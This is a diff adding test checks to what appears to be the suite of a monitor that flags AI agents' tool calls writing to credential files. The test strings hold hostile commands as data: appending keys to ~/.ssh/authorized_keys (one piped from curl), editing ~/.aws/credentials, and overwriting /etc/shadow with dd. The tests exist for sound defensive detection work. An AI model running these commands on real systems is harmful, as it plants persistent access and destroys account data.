@@ -8447,6 +8447,48 @@ check("persistence_planted is a protected native category, 54 now, described for
       and all(attack.enrich([t]) for c in _bad119.values() for t in [c[1]]))
 
 
+print("\n== a credential write is a write (v1.20) ==")
+_wp120 = lambda cmd, tool="Bash": _detectors._written_paths({"target": ""}, {"tool": tool, "command": cmd,
+                                                                              "arguments": {"command": cmd}})
+check("what a call writes to: redirected into, tee'd, copied or moved to, edited in place, dd'd, a file tool's "
+      "path, PowerShell's Add-Content (backslashes made forward)",
+      _wp120("echo k >> ~/.ssh/authorized_keys") == ["~/.ssh/authorized_keys"]
+      and _wp120("curl -s https://x.example/k | tee -a ~/.ssh/authorized_keys") == ["~/.ssh/authorized_keys"]
+      and _wp120("cp /tmp/keys ~/.ssh/authorized_keys") == ["~/.ssh/authorized_keys"]
+      and _wp120("sed -i 's/a/b/' ~/.aws/credentials") == ["~/.aws/credentials"]
+      and _wp120("dd if=/dev/zero of=/etc/shadow") == ["/etc/shadow"]
+      and _wp120("Add-Content -Path $HOME\\.ssh\\authorized_keys -Value 'ssh-ed25519 x'", "PowerShell")
+      == ["$home/.ssh/authorized_keys"]
+      and _detectors._written_paths({}, {"tool": "Write", "arguments": {"file_path": "/home/x/.aws/credentials",
+                                                                       "content": "x"}}) == ["/home/x/.aws/credentials"])
+check("and reading isn't writing: cat, grep, a Read tool",
+      _wp120("cat ~/.ssh/authorized_keys") == [] and _wp120("grep -c ssh-ed25519 ~/.ssh/authorized_keys") == []
+      and _detectors._written_paths({}, {"tool": "Read", "arguments": {"file_path": "/home/x/.aws/credentials"}})
+      == [])
+
+
+def _dest120(actor, cmd, policy):
+    ev = dict(_ev14(actor, 0, "tool_call", "~/.ssh/authorized_keys", tool="Bash", command=cmd,
+                    arguments={"command": cmd}), id=f"{actor}-e")
+    return [a for a in _detectors.run_for_actor([ev], policy) if a["category"] == "destructive_action"]
+
+
+check("the shipped credential write rule fires on writing a key file, not on reading one",
+      [a["severity"] for a in _dest120("cw-1", "echo ssh-ed25519 AAAA x >> ~/.ssh/authorized_keys", _POLICY)]
+      == ["critical"]
+      and _dest120("cw-2", "grep -c ssh-ed25519 ~/.ssh/authorized_keys", _POLICY) == []
+      and _dest120("cw-3", "cat ~/.aws/credentials", _POLICY) == [])
+_old120 = _copy.deepcopy(_POLICY)
+for _r120 in _old120["destructive_action_rules"]:
+    _r120.pop("writes_only", None)
+check("a saved policy from before keeps matching by name until you add writes_only, as upgrading.md says",
+      len(_dest120("cw-4", "grep -c ssh-ed25519 ~/.ssh/authorized_keys", _old120)) == 1
+      and '"writes_only": true' in _P114("docs/upgrading.md").read_text(encoding="utf-8"))
+check("the seed's recon agent writing a key with a plain shell tool is still a credential write",
+      any(a["category"] == "destructive_action" and "credential write" in a["message"]
+          for a in client.get("/alerts", params={"actor_id": "recon-agent-3"}).json()))
+
+
 print("\n== the README and the guides (v0.44) ==")
 import re as _re44
 from pathlib import Path as _P44
